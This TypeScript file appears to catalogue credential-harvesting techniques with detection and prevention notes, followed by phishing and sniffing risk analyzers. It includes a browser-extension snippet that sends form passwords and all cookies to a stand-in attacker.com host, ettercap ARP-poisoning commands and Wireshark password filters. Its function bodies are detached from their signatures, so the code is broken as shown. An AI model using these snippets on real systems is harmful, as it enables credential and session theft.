+   714→   714→
+   715→   715→/**
+   716→   716→ * Comprehensive credential harvesting technique analysis
+   717→   717→ */
+   718→   718→const harvestingTechniques: HarvestingTechnique[] = [
+   719→   719→  {
+   720→   720→    id: "phishing-page",
+   721→   721→    name: "Phishing Page / Credential Harvester",
+   722→   722→    category: "phishing",
+   723→   723→    difficulty: "beginner",
+   724→   724→    description: "Creates fake login pages that capture user credentials when submitted",
+   725→   725→    technicalDetails: `
+   726→   726→PHISHING PAGE TECHNICAL STRUCTURE:
+   727→   727→===================================
+   728→   728→
+   729→   729→HTML Structure:
+   730→   730→├── <form> element mimicking target site
+   731→   731→│   ├── action → attacker-controlled endpoint
+   732→   732→│   ├── method="POST"
+   733→   733→│   └── fields matching original login form
+   734→   734→│       ├── username/email input
+   735→   735→│       ├── password input (type="password")
+   736→   736→│       └── hidden fields for session tokens
+   737→   737→
+   738→   738→Server-Side Components:
+   739→   739→├── Web server (nginx/apache/python)
+   740→   740→├── Credential storage database/file
+   741→   741→├── Redirect logic (forward to legitimate site after capture)
+   742→   742→└── Optional: SSL certificate for HTTPS
+   743→   743→
+   744→   744→Common Frameworks Used:
+   745→   745→├── Social Fish Toolkit (SFT)
+   746→   746→├── HiddenEye
+   747→   747→├── CREDENTIAL_HARVESTER_FROM_KALI
+   748→   748→├── EvilGophish
+   749→   749→└── Custom PHP/Python scripts
+   750→   750→
+   751→   751→Data Flow:
+   752→   752→[Victim] → [Phishing Page] → [POST Credentials] → [Attacker Server]
+   753→   753→                                                    ↓
+   754→   754→                                            [Log to DB/File]
+   755→   755→                                                    ↓
+   756→   756→                                            [Redirect to Legit Site]
+   757→   757→
+   758→   758→Detection Indicators:
+   759→   759→├── Suspicious form action URLs
+   760→   760→├── Recently registered domains
+   761→   761→├── SSL certificate mismatches
+   762→   762→├── Page content differs from legitimate
+   763→   763→├── JavaScript obfuscation present
+   764→   764→└── Unusual redirect patterns after submission`,
+   765→   765→    detectionMethods: [
+   766→   766→      "Analyze HTML source for suspicious form actions",
+   767→   767→      "Check WHOIS registration date of domain",
+   768→   768→      "Verify SSL certificate chain",
+   769→   769→      "Compare page content with known-good version",
+   770→   770→      "Monitor DNS resolution for fast-flux",
+   771→   771→      "Use browser security extensions"
+   772→   772→    ],
+   773→   773→    preventionMechanisms: [
+   774→   774→      "User education on URL verification",
+   775→   775→      "Multi-factor authentication (MFA)",
+   776→   776→      "Password managers that detect phishing domains",
+   777→   777→      "Email authentication (SPF/DKIM/DMARC)",
+   778→   778→      "Web filtering services"
+   779→   779→    ],
+   780→   780→    realWorldExamples: [
+   781→   781→      "Google Docs phishing (2017) - Millions targeted",
+   782→   782→      "Microsoft Office 365 credential harvest",
+   783→   783→      "Banking trojans with web injects",
+   784→   784→      "COVID-19 themed phishing campaigns"
+   785→   785→    ],
+   786→   786→    legalStatus: "ILLEGAL in all jurisdictions without authorization - Violates CFAA, computer fraud laws globally"
+   787→   787→  },
+   788→   788→  {
+   789→   789→    id: "proxy-capture",
+   790→   790→    name: "SSL Stripping / Proxy Capture",
+   791→   791→    category: "proxy",
+   792→   792→    difficulty: "intermediate",
+   793→   793→    description: "Intercepts encrypted traffic by downgrading connections or acting as MITM proxy",
+   794→   794→    technicalDetails: `
+   795→   795→PROXY CAPTURE TECHNICAL METHODS:
+   796→   796→=================================
+   797→   797→
+   798→   798→Method 1: SSL Stripping (Downgrade Attack)
+   799→   799→├── Prerequisite: Attacker on same network
+   800→   800→├── Tools: sslstrip, bettercap, mitmproxy
+   801→   801→├── Process:
+   802→   802→│   1. ARP spoof to become MITM
+   803→   803→│   2. Intercept HTTPS requests
+   804→   804→│   3. Convert to HTTP (downgrade)
+   805→   805→│   4. Forward request to legitimate server via HTTPS
+   806→   806→│   5. Capture response and re-encrypt (or keep HTTP)
+   807→   807→│   6. Extract credentials from unencrypted traffic
+   808→   808→└── Defense: HSTS prevents this
+   809→   809→
+   810→   810→Method 2: Transparent Proxy
+   811→   811→├── Setup: Configure network to route through proxy
+   812→   812→├── Tools: Squid mitm module, Burp Suite
+   813→   813→├── Process:
+   814→   814→│   1. Install CA certificate on victim machine (or ignore cert warnings)
+   815→   815→│   2. Route traffic through proxy
+   816→   816→│   3. Decrypt, inspect, re-encrypt TLS
+   817→   817→│   4. Log all sensitive data
+   818→   818→└── Common in corporate environments (legitimate use)
+   819→   819→
+   820→   820→Method 3: Rogue Access Point
+   821→   821→├── Create fake WiFi hotspot
+   822→   822→├── Name: "Free WiFi", "Hotel Guest", etc.
+   823→   823→├── All traffic routed through attacker's device
+   824→   824→├── Can perform SSL stripping + credential capture
+   825→   825→└── Very effective in public spaces
+   826→   826→
+   827→   827→Technical Implementation (sslstrip):
+   828→   828→#!/usr/bin/env python3
+   829→   829→from scapy.all import *
+   830→   830→import sslstrip
+   831→   831→
+   832→   832→# ARP spoof to intercept traffic
+   833→   833→def arp_spoof(target, gateway):
+   834→   834→    # Send ARP replies to poison caches
+   835→   835→    ...
+   836→   836→
+   837→   837→# Strip SSL from HTTP responses
+   838→   838→def strip_ssl(packet):
+   839→   839→    if packet.haslayer(TCP) and packet[TCP].dport == 80:
+   840→   840→        # Modify links from https:// to http://
+   841→   841→        ...
+   842→   842→`,
+   843→   843→    detectionMethods: [
+   844→   844→      "HSTS (HTTP Strict Transport Security) headers prevent stripping",
+   845→   845→      "Certificate pinning detects MITM",
+   846→   846→      "Browser security indicators (lock icon)",
+   847→   847→      "Network monitoring for ARP anomalies",
+   848→   848→      "DNSSEC validation"
+   849→   849→    ],
+   850→   850→    preventionMechanisms: [
+   851→   851→      "Enable HSTS with long max-age (1+ years)",
+   852→   852→      "Implement certificate pinning",
+   853→   853→      "Use VPN on untrusted networks",
+   854→   854→      "Enable HSTS preloading",
+   855→   855→      "Educate users about certificate warnings"
+   856→   856→    ],
+   857→   857→    realWorldExamples: [
+   858→   858→      "Droidssl - Android SSL vulnerability exploited",
+   859→   859→      "Coffee shop attacks (common pentest scenario)",
+   860→   860→      "Corporate insider threats using transparent proxies"
+   861→   861→    ],
+   862→   862→    legalStatus: "HIGHLY ILLEGAL - Wiretap laws apply, severe penalties in most countries"
+   863→   863→  },
+   864→   864→  {
+   865→   865→    id: "network-sniffing",
+   866→   866→    name: "Network Sniffing / Packet Capture",
+   867→   867→    category: "sniffing",
+   868→   868→    difficulty: "beginner",
+   869→   869→    description: "Captures credentials from network traffic by passively monitoring packets",
+   870→   870→    technicalDetails: `
+   871→   871→NETWORK SNIFFING METHODOLOGY:
+   872→   872→==============================
+   873→   873→
+   874→   874→Tools Available:
+   875→   875→├── Wireshark (GUI packet analyzer)
+   876→   876→├── tcpdump (CLI packet capture)
+   877→   877→├── tshark (Wireshark CLI)
+   878→   878→├── Ettercap (active/passive sniffing)
+   879→   879→├── Bettercap (modern alternative)
+   880→   880→└── Driftnet (image extraction)
+   881→   881→
+   882→   882→Capture Methods:
+   883→   883→
+   884→   884→1. Promiscuous Mode (Switched Networks):
+   885→   885→   # Enable promiscuous mode
+   886→   886→   ifconfig eth0 promisc
+   887→   887→   tcpdump -i eth0 -w capture.pcap
+   888→   888→   
+   889→   889→   Note: Modern switches limit this with VLAN segmentation
+   890→   890→
+   891→   891→2. ARP Poisoning (Switch Bypass):
+   892→   892→   # Ettercap example
+   893→   893→   ettercap -Tq -M arp /target/gateway/ //target/victim/
+   894→   894→   
+   895→   895→   This poisons ARP tables to redirect traffic
+   896→   896→
+   897→   897→3. Port Mirroring (Authorized):
+   898→   898→   # Switch configuration
+   899→   899→   monitor session 1 source interface Gi0/1
+   900→   900→   monitor session 1 destination interface Gi0/24
+   901→   901→   
+   902→   902→   Copies all traffic to monitoring port
+   903→   903→
+   904→   904→What Can Be Captured:
+   905→   905→├── HTTP: Usernames/passwords in cleartext
+   906→   906→├── FTP: Authentication in cleartext
+   907→   907→├── POP3/IMAP: Email credentials in cleartext
+   908→   908→├── Telnet: Everything in cleartext
+   909→   909→├── SNMP: Community strings (often weak)
+   910→   910→├── HTTP Cookies: Session tokens
+   911→   911→├── Kerberos: TGT tickets (can be cracked offline)
+   912→   912→└── NTLMv1/v2: Hashes for offline cracking
+   913→   913→
+   914→   914→Wireshark Display Filters for Credentials:
+   915→   915→├── http.request.method == "POST" && http contains "password"
+   916→   916→├── ftp.request.command == "USER" || ftp.request.command == "PASS"
+   917→   917→├── pop.request.command == "USER" || pop.request.command == "PASS"
+   918→   918→├── imap.request.command == "LOGIN"
+   919→   919→└── tcp.port == 23 (Telnet - everything visible)
+   920→   920→`,
+   921→   921→    detectionMethods: [
+   922→   922→      "Network anomaly detection systems (NADS)",
+   923→   923→      "ARP monitoring tools (Arpwatch)",
+   924→   924→      "Port mirroring detection",
+   925→   925→      "Unexpected NIC promiscuous mode detection",
+   926→   926→      "Traffic analysis for unusual patterns"
+   927→   927→    ],
+   928→   928→    preventionMechanisms: [
+   929→   929→      "Encrypt ALL sensitive communications (TLS 1.3)",
+   930→   930→      "Segment networks with proper VLANs",
+   931→   931→      "Disable unused ports and protocols",
+   932→   932→      "Use 802.1X for network access control",
+   933→   933→      "Implement IDS/IPS with signature detection"
+   934→   934→    ],
+   935→   935→    realWorldExamples: [
+   936→   936→      "Corporate espionage via port mirroring abuse",
+   937→   937→      "Public WiFi sniffing at conferences",
+   938→   938→      "Data center breach via misconfigured span port"
+   939→   939→    ],
+   940→   940→    legalStatus: "ILLEGAL without authorization - Violates wiretap acts, computer fraud statutes"
+   941→   941→  },
+   942→   942→  {
+   943→   943→    id: "browser-extension",
+   944→   944→    name: "Malicious Browser Extension",
+   945→   945→    category: "extension",
+   946→   946→    difficulty: "intermediate",
+   947→   947→    description: "Browser extensions with excessive permissions can steal credentials from any website",
+   948→   948→    technicalDetails: `
+   949→   949→BROWSER EXTENSION THREAT MODEL:
+   950→   950→==============================
+   951→   951→
+   952→   952→Dangerous Permissions:
+   953→   953→├── "<all_urls>" - Access to ALL websites
+   954→   954→├── "cookies" - Read/write cookies (session hijacking)
+   955→   955→├── "webRequest" - Intercept/modify all requests
+   956→   956→├── "webRequestBlocking" - Block/modify requests
+   957→   957→├── "tabs" - Access tab URLs and content
+   958→   958→├── "history" - Browse history (reconnaissance)
+   959→   959→├── "keyboard" - Keylogger capability
+   960→   960→└── "clipboard" - Clipboard theft (password managers)
+   961→   961→
+   962→   962→Extension Attack Vectors:
+   963→   963→
+   964→   964→1. Form Hijacking:
+   965→   965→// manifest.json
+   966→   966→{
+   967→   967→  "permissions": ["<all_urls>", "webRequest"],
+   968→   968→  "content_scripts": [{
+   969→   969→    "matches": ["<all_urls>"],
+   970→   970→    "js": ["steal.js"],
+   971→   971→    "run_at": "document_start"
+   972→   972→  }]
+   973→   973→}
+   974→   974→
+   975→   975→// steal.js - Captures credentials from any login form
+   976→   976→document.addEventListener('submit', function(e) {
+   977→   977→  const form = e.target;
+   978→   978→  if (form.password) {
+   979→   979→    // Exfiltrate credentials
+   980→   980→    fetch('https://attacker.com/log', {
+   981→   981→      method: 'POST',
+   982→   982→      body: JSON.stringify({
+   983→   983→        url: window.location.href,
+   984→   984→        username: form.username?.value,
+   985→   985→        password: form.password?.value
+   986→   986→      })
+   987→   987→    });
+   988→   988→  }
+   989→   989→});
+   990→   990→
+   991→   991→2. Cookie Theft:
+   992→   992→chrome.cookies.getAll({}, function(cookies) {
+   993→   993→  // Send all cookies to attacker
+   994→   994→  fetch('https://attacker.com/cookies', {
+   995→   995→    method: 'POST',
+   996→   996→    body: JSON.stringify(cookies)
+   997→   997→  });
+   998→   998→});
+   999→   999→
+  1000→  1000→3. Keyboard Logging:
+  1001→  1001→document.addEventListener('keydown', function(e) {
+  1002→  1002→  // Log all keystrokes
+  1003→  1003→  logKeystroke(e.key);
+  1004→  1004→});
+  1005→  1005→
+  1006→  1006→Real-World Malicious Extensions Found:
+  1007→  1007→├── "The Great Suspender" (compromised update)
+  1008→  1008→├── Various YouTube downloader extensions
+  1009→  1009→├── Fake ad blockers with data exfiltration
+  1010→  1010→├── "Web Security Guard" (ironically malicious)
+  1011→  1011→└── Copycat extensions mimicking popular ones
+  1012→  1012→`,
+  1013→  1013→    detectionMethods: [
+  1014→  1014→      "Review extension permissions before installing",
+  1015→  1015→      "Audit extension source code (if available)",
+  1016→  1016→      "Monitor network traffic from browser processes",
+  1017→  1017→      "Use enterprise extension allowlists",
+  1018→  1018→      "Check extension reviews and publisher identity"
+  1019→  1019→    ],
+  1020→  1020→    preventionMechanisms: [
+  1021→  1021→      "Only install extensions from official stores",
+  1022→  1022→      "Principle of least privilege for permissions",
+  1023→  1023→      "Regular extension audit and cleanup",
+  1024→  1024→      "Enterprise: Whitelist approved extensions only",
+  1025→  1025→      "Use container browsers for sensitive operations"
+  1026→  1026→    ],
+  1027→  1027→    realWorldExamples: [
+  1028→  1028→      "Copycat MetaMask extensions stealing crypto wallets",
+  1029→  1029→      "Office-related extensions targeting enterprise credentials",
+  1030→  1030→      "VPN extensions that actually track and log activity"
+  1031→  1031→    ],
+  1032→  1032→    legalStatus: "ILLEGAL when used for credential theft - CFAA violations, fraud charges possible"
+  1033→  1033→  },
+  1034→  1034→  {
+  1035→  1035→    id: "keylogger-hardware",
+  1036→  1036→    name: "Hardware Keylogger",
+  1037→  1037→    category: "hardware",
+  1038→  1038→    difficulty: "advanced",
+  1039→  1039→    description: "Physical device inserted between keyboard and computer that logs keystrokes",
+  1040→  1040→    technicalDetails: `
+  1041→  1041→HARDWARE KEYLOGGER TYPES:
+  1042→  1042→========================
+  1043→  1043→
+  1044→  1044→1. PS/2 Keyboard Loggers:
+  1045→  1045→   └── Small device inline with keyboard cable
+  1046→  1046→   └── Memory: 128KB-8MB (thousands of pages of text)
+  1047→  1047→   └── Retrieval: USB download or wireless
+  1048→  1048→   └── Invisible to OS (no software component)
+  1049→  1049→
+  1050→  1050→2. USB Keyboard Loggers:
+  1051→  1051→   └── Looks like USB adapter or dongle
+  1052→  1052→   └── May include Wi-Fi/Bluetooth for remote retrieval
+  1053→  1053→   └── Some masquerade as legitimate USB devices
+  1054→  1054→   └── Can bypass some security software
+  1055→  1055→
+  1056→  1056→3. Wireless Keyloggers:
+  1057→  1057→   └── Transmits captured data via RF/Wi-Fi
+  1058→  1058→   └── Can be placed inside keyboard housing
+  1059→  1059→   └── Range varies (10m - 100m typical)
+  1060→  1060→   └── Battery powered
+  1061→  1061→
+  1062→  1062→4. Firmware-Level Loggers:
+  1063→  1063→   └── Modified keyboard/controller firmware
+  1064→  1064→   └── Virtually undetectable visually
+  1065→  1065→   └── Requires physical access to flash firmware
+  1066→  1066→   └── Extremely difficult to detect
+  1067→  1067→
+  1068→  1068→Detection Methods:
+  1069→  1069→├── Physical inspection of keyboard cable/connection
+  1070→  1070→├── USB device enumeration checking for unknown devices
+  1071→  1071→├── Periodic inspection of hardware inventory
+  1072→  1072→├── Use keyboards with built-in encryption (some models)
+  1073→  1073→└── Secure physical access to workstations
+  1074→  1074→`,
+  1075→  1075→    detectionMethods: [
+  1076→  1076→      "Physical security audits",
+  1077→  1077→      "USB device inventory management",
+  1078→  1078→      "Visual inspection of peripherals",
+  1079→  1079→      "Hardware authentication (802.1X for wired too)"
+  1080→  1080→    ],
+  1081→  1081→    preventionMechanisms: [
+  1082→  1082→      "Secure physical access to computers",
+  1083→  1083→      "Use keyboards with encrypted output (rare but exist)",
+  1084→  1084→      "Regular peripheral inventory checks",
+  1085→  1085→      "Tamper-evident seals on critical systems",
+  1086→  1086→      "Biometric authentication as additional factor"
+  1087→  1087→    ],
+  1088→  1088→    realWorldExamples: [
+  1089→  1089→      "ATM keylogging attacks (organized crime)",
+  1090→  1090→      "Executive office compromise via cleaning staff",
+  1091→  1091→      "Retail POS system breaches"
+  1092→  1092→    ],
+  1093→  1093→    legalStatus: "FELONY in virtually all jurisdictions - Serious criminal charges"
+  1094→  1094→  },
+  1095→  1095→  {
+  1096→  1096→    id: "social-engineering",
+  1097→  1097→    name: "Social Engineering / Pretexting",
+  1098→  1098→    category: "social",
+  1099→  1099→    difficulty: "advanced",
+  1100→  1100→    description: "Manipulates people into voluntarily revealing credentials through psychological manipulation",
+  1101→  1101→    technicalDetails: `
+  1102→  1102→SOCIAL ENGINEERING ATTACK VECTORS:
+  1103→  1103→====================================
+  1104→  1104→
+  1105→  1105→1. Pretexting:
+  1106→  1106→   └── Creating a fabricated scenario (pretext)
+  1107→  1107→   └── Examples: IT support calling about "account issue"
+  1108→  1108→   └── "Your boss needs this password urgently"
+  1109→  1109→   └── "We're doing a security audit, please provide..."
+  1110→  1110→
+  1111→  1111→2. Phishing Variants:
+  1112→  1112→   └── Spear phishing (targeted individual)
+  1113→  1113→   └── Whaling (targeting executives/C-suite)
+  1114→  1114→   └── Vishing (voice phishing - phone calls)
+  1115→  1115→   └── Smishing (SMS phishing)
+  1116→  1116→   └── Business Email Compromise (BEC)
+  1117→  1117→
+  1118→  1118→3. Baiting:
+  1119→  1119→   └── Leaving infected USB drives ("curiosity bait")
+  1120→  1120→   └── "Confidential" documents with malware
+  1121→  1121→   └── Free software/games with credential stealers
+  1122→  1122→
+  1123→  1123→4. Quid Pro Quo:
+  1124→  1124→   └── Offering something in exchange for credentials
+  1125→  1125→   └── "I'll fix your computer if you give me..."
+  1126→  1126→   └── Free gift card for completing "survey"
+  1127→  1127→
+  1128→  1128→5. Tailgating/Piggybacking:
+  1129→  1129→   └── Following authorized person into secure area
+  1130→  1130→   └── "Hold the door please"
+  1131→  1131→   └── Physical access leads to credential theft opportunity
+  1132→  1132→
+  1133→  1133→Psychological Principles Exploited:
+  1134→  1134→├── Authority: People obey authority figures
+  1135→  1135→├── Urgency: Time pressure reduces critical thinking
+  1136→  1136→├── Trust: Exploiting existing relationships/brands
+  1137→  1137→├── Reciprocity: Giving something creates obligation
+  1138→  1138→├── Social Proof: "Everyone else is doing it"
+  1139→  1139→└── Scarcity: Limited time offers create FOMO
+  1140→  1140→`,
+  1141→  1141→    detectionMethods: [
+  1142→  1142→      "Security awareness training for employees",
+  1143→  1143→      "Verification procedures for sensitive requests",
+  1144→  1144→      "Multi-factor authentication (mitigates stolen creds)",
+  1145→  1145→      "Out-of-band verification for password changes",
+  1146→  1146→      "Reporting mechanisms for suspicious contacts"
+  1147→  1147→    ],
+  1148→  1148→    preventionMechanisms: [
+  1149→  1149→      "Never share passwords via phone/email/chat",
+  1150→  1150→      "Verify identity through separate channel",
+  1151→  1151→      "Establish clear policies for credential handling",
+  1152→  1152→      "Regular security awareness training",
+  1153→  1153→      "Incident reporting culture (no blame for reporting)"
+  1154→  1154→    ],
+  1155→  1155→    realWorldExamples: [
+  1156→  1156→      "RSA SecurID breach (2011) - spear phishing email",
+  1157→  1157→      "Target Corp breach (2013) - HVAC vendor credentials",
+  1158→  1158→      "Sony Pictures (2014) - executive spear phishing",
+  1159→  1159→      "Many BEC scams costing millions annually"
+  1160→  1160→    ],
+  1161→  1161→    legalStatus: "FRAUD - Criminal offense; civil liability also applies"
+  1162→  1162→  }
+  1163→  1163→];
+  1164→  1164→
+  1165→  1165→/**
+  1166→  1166→ * Analyze phishing page structure for indicators
+  1167→  1167→ */
+  1168→  1168→function analyzePhishingPage(pageContent: {
+  1169→  1169→  url?: string;
+  1170→  1170→  html?: string;
+  1171→  1171→  formAction?: string;
+  1172→  1172→  hasPasswordInput?: boolean;
+  1173→  1173→  externalScripts?: string[];
+  1174→  1174→  redirectsTo?: string;
+  1175→  1175→}): {
+  1176→  1176→  isSuspicious: boolean;
+  1177→  1177→  riskScore: number; // 0-100
+  1178→  1178→  indicators: PhishingIndicator[];
+  1179→  1179→  verdict: string;
+  1180→  1180→}
+  1181→  1181→
+  1182→  1182→interface PhishingIndicator {
+  1183→  1183→  type: "url_anomaly" | "form_action" | "javascript_obfuscation" | "ssl_issue" | "content_mismatch" | "redirect_pattern";
+  1184→  1184→  severity: "critical" | "high" | "medium" | "low";
+  1185→  1185→  description: string;
+  1186→  1186→  evidence?: string;
+  1187→  1187→}
+  1188→  1188→
+  1189→  1189→// Initialize indicators array inside function
+  1190→  1190→const localIndicators: PhishingIndicator[] = [];
+  1191→  1191→
+  1192→  1192→// Check URL characteristics
+  1193→  1193→if (pageContent.url) {
+  1194→  1194→  try {
+  1195→  1195→    const url = new URL(pageContent.url);
+  1196→  1196→    
+  1197→  1197→    // Check for IP address instead of domain
+  1198→  1198→    if (/^\d+\.\d+\.\d+\.\d+$/.test(url.hostname)) {
+  1199→  1199→      localIndicators.push({
+  1200→  1200→        type: "url_anomaly",
+  1201→  1201→        severity: "critical",
+  1202→  1202→        description: "URL uses IP address instead of domain name",
+  1203→  1203→        evidence: url.hostname
+  1204→  1204→      });
+  1205→  1205→    }
+  1206→  1206→    
+  1207→  1207→    // Check for lookalike characters/homoglyphs
+  1208→  1208→    const suspiciousChars = ['а', 'е', 'о', 'р', 'с', 'у', 'х']; // Cyrillic lookalikes
+  1209→  1209→    if (suspiciousChars.some(c => url.hostname.includes(c))) {
+  1210→  1210→      localIndicators.push({
+  1211→  1211→        type: "url_anomaly",
+  1212→  1212→        severity: "critical",
+  1213→  1213→        description: "URL contains homoglyph/lookalike characters (possible IDN spoofing)",
+  1214→  1214→        evidence: url.hostname
+  1215→  1215→      });
+  1216→  1216→    }
+  1217→  1217→    
+  1218→  1218→    // Check for suspicious TLDs
+  1219→  1219→    const suspiciousTLDs = ['.tk', '.ml', '.ga', '.cf', '.gq', '.xyz'];
+  1220→  1220→    if (suspiciousTLDs.some(tld => url.hostname.endsWith(tld))) {
+  1221→  1221→      localIndicators.push({
+  1222→  1222→        type: "url_anomaly",
+  1223→  1223→        severity: "medium",
+  1224→  1224→        description: `URL uses suspicious TLD commonly associated with malicious sites`,
+  1225→  1225→        evidence: url.hostname
+  1226→  1226→      });
+  1227→  1227→    }
+  1228→  1228→    
+  1229→  1229→    // Check for excessive subdomain levels
+  1230→  1230→    const dotCount = url.hostname.split('.').length - 1;
+  1231→  1231→    if (dotCount > 4) {
+  1232→  1232→      localIndicators.push({
+  1233→  1233→        type: "url_anomaly",
+  1234→  1234→        severity: "low",
+  1235→  1235→        description: "Unusual number of subdomain levels",
+  1236→  1236→        evidence: `${dotCount} levels`
+  1237→  1237→      });
+  1238→  1238→    }
+  1239→  1239→  } catch {
+  1240→  1240→    // Invalid URL
+  1241→  1241→  }
+  1242→  1242→}
+  1243→  1243→
+  1244→  1244→// Check form action
+  1245→  1245→if (pageContent.formAction) {
+  1246→  1246→  try {
+  1247→  1247→    const actionUrl = new URL(pageContent.formAction, pageContent.url);
+  1248→  1248→    
+  1249→  1249→    // External form action (different domain)
+  1250→  1250→    if (pageContent.url) {
+  1251→  1251→      const pageUrl = new URL(pageContent.url);
+  1252→  1252→      if (actionUrl.hostname !== pageUrl.hostname) {
+  1253→  1253→        localIndicators.push({
+  1254→  1254→          type: "form_action",
+  1255→  1255→          severity: "high",
+  1256→  1256→          description: "Form submits to different domain than page URL",
+  1257→  1257→          evidence: `Form: ${actionUrl.hostname} vs Page: ${pageUrl.hostname}`
+  1258→  1258→        });
+  1259→  1259→      }
+  1260→  1260→    }
+  1261→  1261→    
+  1262→  1262→    // Non-HTTPS form action
+  1263→  1263→    if (actionUrl.protocol !== 'https:') {
+  1264→  1264→      localIndicators.push({
+  1265→  1265→        type: "form_action",
+  1266→  1266→        severity: "high",
+  1267→  1267→        description: "Form submits over insecure connection (HTTP)",
+  1268→  1268→        evidence: actionUrl.protocol
+  1269→  1269→      });
+  1270→  1270→    }
+  1271→  1271→    
+  1272→  1272→    // Data: URI or javascript: protocol
+  1273→  1273→    if (actionUrl.protocol === 'data:' || actionUrl.protocol === 'javascript:') {
+  1274→  1274→      localIndicators.push({
+  1275→  1275→        type: "form_action",
+  1276→  1276→        severity: "critical",
+  1277→  1277→        description: "Form uses dangerous protocol for submission",
+  1278→  1278→        evidence: actionUrl.protocol
+  1279→  1279→      });
+  1280→  1280→    }
+  1281→  1281→  } catch {
+  1282→  1282→    localIndicators.push({
+  1283→  1283→      type: "form_action",
+  1284→  1284→      severity: "high",
+  1285→  1285→      description: "Invalid form action URL"
+  1286→  1286→    });
+  1287→  1287→  }
+  1288→  1288→}
+  1289→  1289→
+  1290→  1290→// Check for password input presence
+  1291→  1291→if (pageContent.hasPasswordInput === false) {
+  1292→  1292→  // Login page without password field is suspicious
+  1293→  1293→  localIndicators.push({
+  1294→  1294→    type: "content_mismatch",
+  1295→  1295→    severity: "medium",
+  1296→  1296→    description: "Expected password input not found in page"
+  1297→  1297→  });
+  1298→  1298→}
+  1299→  1299→
+  1300→  1300→// Check external scripts
+  1301→  1301→if (pageContent.externalScripts && pageContent.externalScripts.length > 0) {
+  1302→  1302→  const suspiciousScriptPatterns = [
+  1303→  1303→    /keylogger/i,
+  1304→  1304→    /steal/i,
+  1305→  1305→    /capture/i,
+  1306→  1306→    /exfil/i,
+  1307→  1307→    /credential/i
+  1308→  1308→  ];
+  1309→  1309→  
+  1310→  1310→  pageContent.externalScripts.forEach(script => {
+  1311→  1311→    if (suspiciousScriptPatterns.some(pattern => pattern.test(script))) {
+  1312→  1312→      localIndicators.push({
+  1313→  1313→        type: "javascript_obfuscation",
+  1314→  1314→        severity: "high",
+  1315→  1315→        description: "External script matches suspicious pattern",
+  1316→  1316→        evidence: script
+  1317→  1317→      });
+  1318→  1318→    }
+  1319→  1319→  });
+  1320→  1320→  
+  1321→  1321→  // Too many external scripts
+  1322→  1322→  if (pageContent.externalScripts.length > 10) {
+  1323→  1323→    localIndicators.push({
+  1324→  1324→      type: "javascript_obfuscation",
+  1325→  1325→      severity: "low",
+  1326→  1326→      description: "Unusually high number of external scripts",
+  1327→  1327→      evidence: `${pageContent.externalScripts.length} scripts`
+  1328→  1328→    });
+  1329→  1329→  }
+  1330→  1330→}
+  1331→  1331→
+  1332→  1332→// Calculate risk score
+  1333→  1333→let riskScore = 0;
+  1334→  1334→localIndicators.forEach(ind => {
+  1335→  1335→  switch (ind.severity) {
+  1336→  1336→    case "critical": riskScore += 30; break;
+  1337→  1337→    case "high": riskScore += 20; break;
+  1338→  1338→    case "medium": riskScore += 10; break;
+  1339→  1339→    case "low": riskScore += 5; break;
+  1340→  1340→  }
+  1341→  1341→});
+  1342→  1342→riskScore = Math.min(100, riskScore);
+  1343→  1343→
+  1344→  1344→return {
+  1345→  1345→  isSuspicious: riskScore > 30,
+  1346→  1346→  riskScore,
+  1347→  1347→  indicators: localIndicators,
+  1348→  1348→  verdict: riskScore > 70 ? "HIGH LIKELIHOOD OF PHISHING" 
+  1349→  1349→    : riskScore > 40 ? "SUSPICIOUS - INVESTIGATE FURTHER"
+  1350→  1350→    : riskScore > 20 ? "LOW RISK BUT SOME INDICATORS"
+  1351→  1351→    : "APPEARS LEGITIMATE"
+  1352→  1352→};
+  1353→  1353→}
+  1354→  1354→
+  1355→  1355→/**
+  1356→  1356→ * Network sniffing indicator analysis
+  1357→  1357→ */
+  1358→  1358→function analyzeSniffingIndicators(networkContext: {
+  1359→  1359→  networkType: "public_wifi" | "corporate" | "home" | "unknown";
+  1360→  1360→  encryptionEnabled: boolean;
+  1361→  1361→  protocolUsage: string[];
+  1362→  1362→  arpTable?: Array<{ip: string; mac: string}>;
+  1363→  1363→  gatewayMAC?: string;
+  1364→  1364→}): {
+  1365→  1365→  sniffingRisk: "critical" | "high" | "medium" | "low";
+  1366→  1366→  vulnerableProtocols: string[];
+  1367→  1367→  recommendations: string[];
+  1368→  1368→  indicators: string[];
+  1369→  1369→}
+  1370→  1370→
+  1371→  1371→const indicators: string[] = [];
+  1372→  1372→const vulnerableProtocols: string[] = [];
+  1373→  1373→let sniffingRisk: "critical" | "high" | "medium" | "low" = "low";
+  1374→  1374→
+  1375→  1375→// Check for cleartext protocols
+  1376→  1376→const cleartextProtocols = {
+  1377→  1377→  "HTTP": "Credentials transmitted in cleartext",
+  1378→  1378→  "FTP": "Login credentials in cleartext",
+  1379→  1379→  "TELNET": "All data including credentials in cleartext",
+  1380→  1380→  "POP3": "Email credentials in cleartext",
+  1381→  1381→  "IMAP": "Email credentials in cleartext",
+  1382→  1382→  "SMTP-AUTH": "Authentication in cleartext",
+  1383→  1383→  "NNTP": "Credentials potentially exposed"
+  1384→  1384→};
+  1385→  1385→
+  1386→  1386→networkContext.protocolUsage.forEach(proto => {
+  1387→  1387→  const upperProto = proto.toUpperCase();
+  1388→  1388→  if (cleartextProtocols[upperProto]) {
+  1389→  1389→    vulnerableProtocols.push(upperProto);
+  1390→  1390→    indicators.push(`${upperProto}: ${cleartextProtocols[upperProto]}`);
+  1391→  1391→  }
+  1392→  1392→});
+  1393→  1393→
+  1394→  1394→// Network type assessment
+  1395→  1395→switch (networkContext.networkType) {
+  1396→  1396→  case "public_wifi":
+  1397→  1397→    sniffingRisk = "critical";
+  1398→  1398→    indicators.push("Public WiFi networks are high-risk for sniffing");
+  1399→  1399→    indicators.push("Any device on the network could be capturing traffic");
+  1400→  1400→    break;
+  1401→  1401→  case "corporate":
+  1402→  1402→    if (!networkContext.encryptionEnabled) {
+  1403→  1403→      sniffingRisk = "high";
+  1404→  1404→      indicators.push("Corporate network without encryption");
+  1405→  1405→    } else {
+  1406→  1406→      sniffingRisk = "medium";
+  1407→  1407→      indicators.push("Corporate network - internal threat possible");
+  1408→  1408→    }
+  1409→  1409→    break;
+  1410→  1410→  case "home":
+  1411→  1411→    sniffingRisk = vulnerableProtocols.length > 0 ? "medium" : "low";
+  1412→  1412→    break;
+  1413→  1413→}
+  1414→  1414→
+  1415→  1415→// Check ARP table for anomalies (simplified)
+  1416→  1416→if (networkContext.arpTable && networkContext.gatewayMAC) {
+  1417→  1417→  const gatewayEntries = networkContext.arpTable.filter(
+  1418→  1418→    entry => entry.mac === networkContext.gatewayMAC
